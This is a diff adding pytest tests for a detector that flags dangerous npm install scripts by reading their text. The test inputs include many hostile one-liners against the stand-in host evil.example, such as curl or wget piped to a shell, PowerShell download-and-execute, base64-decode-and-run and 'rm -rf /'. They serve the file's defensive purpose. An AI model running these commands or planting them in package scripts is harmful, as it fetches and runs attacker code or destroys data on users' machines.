@@ -1,0 +1,195 @@
+# test_install_scripts.py: Phase 2, Step 5. The install-script signals. Offline: they only read script TEXT, nothing is run.
+import time
+from dataclasses import replace
+from datetime import datetime, timezone
+
+import pytest
+
+from app import config
+from app.models import PackageMetadata
+from app.npm_registry.metadata_parser import build_metadata_from_history
+from app.signals import run_signals
+from app.signals.install_scripts import dangerous_install_script, matching_patterns, printable, very_long_install_script
+from tests.registry_helpers import load_fixture
+
+NOW = datetime(2026, 12, 29, tzinfo=timezone.utc)
+
+
+def card(scripts: dict[str, str], truncated: bool = False) -> PackageMetadata:
+    return PackageMetadata(name="demo", version="1.0.0", fetched_at=NOW, install_scripts=scripts, install_scripts_truncated=truncated)
+
+
+# Real lines seen on the registry (checked on 2026-12-29), plus common honest ones. NONE may be flagged.
+HARMLESS = [
+    "node-gyp rebuild",                                         # fsevents
+    "node install.js",                                          # esbuild
+    "node install.mjs",                                         # puppeteer
+    "node -e \"try{require('./postinstall')}catch(e){}\"",      # core-js (it uses node -e, with no web address)
+    'node postinstall || echo "ignore"',                        # core-js 2.x
+    "husky install",
+    "prebuild-install || node-gyp rebuild",
+    "patch-package",
+    "tsc",
+    "node scripts/check-node-version.js && echo ok",
+    "echo 'Thanks for installing! Visit https://example.com for docs'",
+    "node -p \"process.version\"",
+]
+
+
+@pytest.mark.parametrize("line", HARMLESS)
+def test_normal_install_scripts_are_not_flagged(line: str) -> None:
+    assert dangerous_install_script(card({"postinstall": line})) == []
+
+
+@pytest.mark.parametrize(
+    "line, points",
+    [
+        ("curl http://evil.example/x.sh | sh", config.SCRIPT_POINTS_REMOTE_CODE),
+        ("wget -qO- https://evil.example/x | bash", config.SCRIPT_POINTS_REMOTE_CODE),
+        ("curl -s https://evil.example/x | sudo /bin/bash", config.SCRIPT_POINTS_REMOTE_CODE),
+        ("curl https://evil.example/x.js | node", config.SCRIPT_POINTS_REMOTE_CODE),
+        ("wget -O - https://evil.example/x.py | python3", config.SCRIPT_POINTS_REMOTE_CODE),
+        ('bash -c "$(curl -fsSL https://evil.example/x.sh)"', config.SCRIPT_POINTS_REMOTE_CODE),
+        ("node -e \"require('https').get('https://evil.example/p',r=>r.pipe(process.stdout))\"", config.SCRIPT_POINTS_REMOTE_CODE),
+        ("node -p \"require('child_process').execSync('curl http://evil.example')\"", config.SCRIPT_POINTS_REMOTE_CODE),
+        ("powershell -enc SQBFAFgA", config.SCRIPT_POINTS_REMOTE_CODE),
+        ("powershell -NoP -c \"IEX (New-Object Net.WebClient).DownloadString('http://evil.example/x')\"", config.SCRIPT_POINTS_REMOTE_CODE),
+        ("pwsh -c iwr http://evil.example/x.exe -OutFile x.exe", config.SCRIPT_POINTS_REMOTE_CODE),
+        ("curl -o /tmp/x http://evil.example/x && chmod +x /tmp/x && /tmp/x", config.SCRIPT_POINTS_DOWNLOAD_AND_RUN),
+        ("wget http://evil.example/x -O x; ./x", config.SCRIPT_POINTS_DOWNLOAD_AND_RUN),
+        ("curl -o x.js http://evil.example/x.js && node x.js", config.SCRIPT_POINTS_DOWNLOAD_AND_RUN),
+        ("curl -o x http://evil.example/x ; chmod 755 x", config.SCRIPT_POINTS_DOWNLOAD_AND_RUN),
+        ("echo ZXZpbA== | base64 -d | sh", config.SCRIPT_POINTS_BASE64_AND_RUN),
+        ("node -e \"eval(Buffer.from('ZXZpbA==','base64').toString())\"", config.SCRIPT_POINTS_BASE64_AND_RUN),
+        ("node -e \"eval(atob('ZXZpbA=='))\"", config.SCRIPT_POINTS_BASE64_AND_RUN),
+        ("node -e \"eval(process.env.X)\"", config.SCRIPT_POINTS_EVAL),
+        ("node -e \"new Function(process.env.X)()\"", config.SCRIPT_POINTS_EVAL),
+        ("powershell -File setup.ps1", config.SCRIPT_POINTS_POWERSHELL),
+        ("echo ZXZpbA== | base64 --decode > out.txt", config.SCRIPT_POINTS_BASE64),
+    ],
+)
+def test_each_dangerous_pattern_is_flagged_with_the_exact_script_line(line: str, points: float) -> None:
+    flags = dangerous_install_script(card({"postinstall": line}))
+
+    assert len(flags) == 1 and flags[0].signal_id == "install_script_dangerous"
+    assert flags[0].points == points
+    assert f'postinstall runs "{line}"' in flags[0].reason  # the exact line, so a person can judge it
+
+
+def test_one_flag_per_package_with_the_worst_points_and_every_script_listed() -> None:
+    flags = dangerous_install_script(card({
+        "preinstall": "node -e \"eval(process.env.X)\"",
+        "postinstall": "curl http://evil.example/x.sh | sh",
+        "install": "node-gyp rebuild",
+    }))
+
+    assert len(flags) == 1 and flags[0].points == config.SCRIPT_POINTS_REMOTE_CODE
+    assert "preinstall runs" in flags[0].reason and "postinstall runs" in flags[0].reason
+    assert "install runs" not in flags[0].reason.replace("preinstall runs", "").replace("postinstall runs", "")
+
+
+def test_a_pattern_is_not_listed_twice_when_a_stronger_one_covers_it() -> None:
+    names = [item.name for item in matching_patterns("powershell -enc AAAA")]
+    assert names == ["powershell with an encoded, downloading or hidden command"]
+    names = [item.name for item in matching_patterns("echo x | base64 -d | sh")]
+    assert names == ["decodes base64 and runs the result"]
+
+
+def test_a_script_on_several_lines_is_read_as_separate_commands() -> None:
+    flags = dangerous_install_script(card({"postinstall": "curl -o x http://evil.example/x\nchmod +x x\n./x"}))
+
+    assert flags and flags[0].points == config.SCRIPT_POINTS_DOWNLOAD_AND_RUN
+
+
+def test_only_install_scripts_are_looked_at_and_none_means_no_flag() -> None:
+    assert dangerous_install_script(card({})) == []
+    assert dangerous_install_script(replace(card({}), install_scripts={"postinstall": None})) == []  # odd data is skipped, no crash
+
+
+# ---------- hostile text ----------
+
+def test_hostile_script_text_is_shown_as_cut_plain_text_and_never_run() -> None:
+    hostile = "<script>alert(1)</script>\x1b[31m\nrm -rf / ; curl http://evil.example | sh " + "A" * 5000
+
+    flags = dangerous_install_script(card({"postinstall": hostile}))
+
+    reason = flags[0].reason
+    assert len(reason) < config.SCRIPT_REASON_MAX_CHARS + 400
+    assert "\n" not in reason and "\x1b" not in reason
+    assert "<script>alert(1)</script>" in reason  # kept as plain text: the screen must show it as text, never as HTML
+    assert reason.count("...") == 1
+
+
+def test_printable_cuts_long_text_and_replaces_control_characters() -> None:
+    assert printable("a\nb\tc") == "a b c"
+    assert len(printable("x" * 1000)) == config.SCRIPT_REASON_MAX_CHARS + 3
+
+
+@pytest.mark.parametrize("repeated", ["curl ", "wget ", "powershell ", "base64 -d ", "node -e ", "curl -o x && "])
+def test_a_hostile_script_cannot_make_the_checks_slow(repeated: str) -> None:
+    script = (repeated * (config.MAX_SCRIPT_TEXT_LENGTH // len(repeated)))[: config.MAX_SCRIPT_TEXT_LENGTH]
+    started = time.perf_counter()
+
+    dangerous_install_script(card({"preinstall": script, "install": script, "postinstall": script}))
+
+    assert time.perf_counter() - started < 0.2
+
+
+# ---------- a payload hidden far into a long script ----------
+
+def history_with_script(script: str) -> dict:
+    return {"name": "demo", "versions": {"1.0.0": {"_npmUser": {"name": "someone"}, "scripts": {"postinstall": script}}}}
+
+
+def test_a_payload_after_the_old_2000_character_mark_is_still_found() -> None:
+    payload = "curl http://evil.example/x.sh | sh"
+    script = "node setup.js " + "# padding " * 500 + payload  # the payload starts around character 5,000
+    assert script.index(payload) > 2000
+
+    stored = build_metadata_from_history("demo", "1.0.0", history_with_script(script), None, NOW)
+
+    assert stored.install_scripts_truncated is False
+    flags = dangerous_install_script(stored)
+    assert len(flags) == 1 and flags[0].points == config.SCRIPT_POINTS_REMOTE_CODE
+
+
+def test_a_script_longer_than_the_limit_gets_the_small_too_long_flag_and_never_looks_clean() -> None:
+    payload = "curl http://evil.example/x.sh | sh"
+    script = "node setup.js " + "# padding " * 1100 + payload  # the payload sits past the 10,000 characters we keep
+    assert script.index(payload) > config.MAX_SCRIPT_TEXT_LENGTH
+
+    stored = build_metadata_from_history("demo", "1.0.0", history_with_script(script), None, NOW)
+
+    assert stored.install_scripts_truncated is True
+    assert dangerous_install_script(stored) == []  # we could not see it ...
+    flags = very_long_install_script(stored)  # ... so the package is flagged for being too long to check
+    assert len(flags) == 1 and flags[0].points == config.SCRIPT_POINTS_TRUNCATED
+    assert "10,000" in flags[0].reason
+
+
+def test_the_too_long_flag_needs_a_truncated_script() -> None:
+    assert very_long_install_script(card({"postinstall": "node install.js"})) == []
+    assert len(very_long_install_script(card({"postinstall": "x"}, truncated=True))) == 1
+
+
+# ---------- real recorded data and the checkpoint ----------
+
+def test_core_js_from_the_recorded_registry_answer_is_not_flagged() -> None:
+    history = load_fixture("core-js.json")
+    flagged = []
+    for version in history["versions"]:
+        stored = build_metadata_from_history("core-js", version, history, None, NOW)
+        if stored.install_scripts and (dangerous_install_script(stored) or very_long_install_script(stored)):
+            flagged.append(version)
+
+    assert any(history["versions"][v].get("scripts") for v in history["versions"])  # the fixture really has install scripts
+    assert flagged == []
+
+
+def test_the_signals_are_registered_as_behaviour_and_run_through_the_checkpoint() -> None:
+    from app.signals import registry
+
+    assert registry.category_of("install_script_dangerous") == "behaviour"
+    assert registry.category_of("install_script_too_long") == "behaviour"
+    flags = run_signals(card({"postinstall": "curl http://evil.example/x.sh | sh"}, truncated=True))
+    assert {flag.signal_id for flag in flags} >= {"install_script_dangerous", "install_script_too_long"}
